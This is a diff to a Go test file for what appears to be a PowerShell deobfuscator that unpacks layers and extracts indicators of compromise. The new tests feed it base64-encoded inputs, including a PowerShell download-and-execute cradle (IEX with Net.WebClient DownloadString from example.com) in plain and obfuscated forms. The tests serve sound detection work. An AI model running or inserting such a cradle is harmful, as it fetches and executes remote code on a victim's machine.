@@ -422,6 +422,14 @@ func TestRunHostile(t *testing.T) {
 	} {
 		srcs = append(srcs, l.head+l.unit, l.head+repeat(l.unit, size/2))
 	}
+	// Decoded text to go on with: a lot of it, and many of them.
+	var many strings.Builder
+	for i := 0; many.Len() < size; i++ {
+		text := fmt.Sprintf("foo ('a'+'b%d')", i)
+		fmt.Fprintf(&many, "foo ([Text.Encoding]::ASCII.GetString([Convert]::FromBase64String('%s')));", base64.StdEncoding.EncodeToString([]byte(text)))
+	}
+	srcs = append(srcs, many.String(), "foo([Text.Encoding]::ASCII.GetString([Convert]::FromBase64String('"+
+		base64.StdEncoding.EncodeToString([]byte(repeat("('a'+'b');", size/4*3)))+"')))")
 	for _, src := range srcs {
 		var took time.Duration
 		var peak uint64
@@ -647,5 +655,39 @@ func TestIndicatorsPutTogether(t *testing.T) {
 		if r := Run(tt[0], Options{}); tt[1] != "" && !hasIOC(r, tt[1], tt[2]) {
 			t.Errorf("Run(%q)\n%s\n%v lacks %s", tt[0], layersOf(r), r.IOCs, tt[2])
 		}
+	}
+}
+
+// Text that a script makes of bytes and does not run where it stands is read
+// as a script of its own, and names no indicator that it does not hold.
+func TestRunDecodedText(t *testing.T) {
+	b64 := func(s string) string { return base64.StdEncoding.EncodeToString([]byte(s)) }
+	const plain = `IEX (New-Object Net.WebClient).DownloadString('http://example.com/a')`
+	hidden := `iex ('IEX (New-Object Net.WebClient).DownloadString(''http://exam'+'ple.com/a'')')`
+	text := func(s string) string {
+		return `[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('` + b64(s) + `'))`
+	}
+	for in, want := range map[string]string{
+		`foo (` + text(hidden) + `)`:                       "fold, base64 (utf-8), iex",
+		`foo (` + text(plain) + `);foo`:                    "fold, base64 (utf-8)",
+		`$t=` + text(hidden) + `;iex $t`:                   "fold, iex, iex",
+		`$t=` + text(hidden) + `;foo;iex $t`:               "fold, base64 (utf-8), iex",
+		`foo (` + text(hidden) + `) (` + text("b c") + `)`: "fold, base64 (utf-8), iex, bytes",
+	} {
+		r := Run(in, Options{})
+		var got []string
+		for _, l := range r.Layers {
+			got = append(got, l.Technique)
+		}
+		if s := strings.Join(got, ", "); s != want {
+			t.Errorf("Run(%q): %s, want %s\n%s", in, s, want, layersOf(r))
+		}
+		if len(r.IOCs) != 1 || !hasIOC(r, "url", "http://example.com/a") {
+			t.Errorf("Run(%q): %+v", in, r.IOCs)
+		}
+	}
+	// A character that a number stands for makes no text of bytes.
+	if r := Run(`foo ('it'+[char]39+'s a long story')`, Options{}); len(r.Layers) != 1 {
+		t.Errorf("layers %s", layersOf(r))
 	}
 }
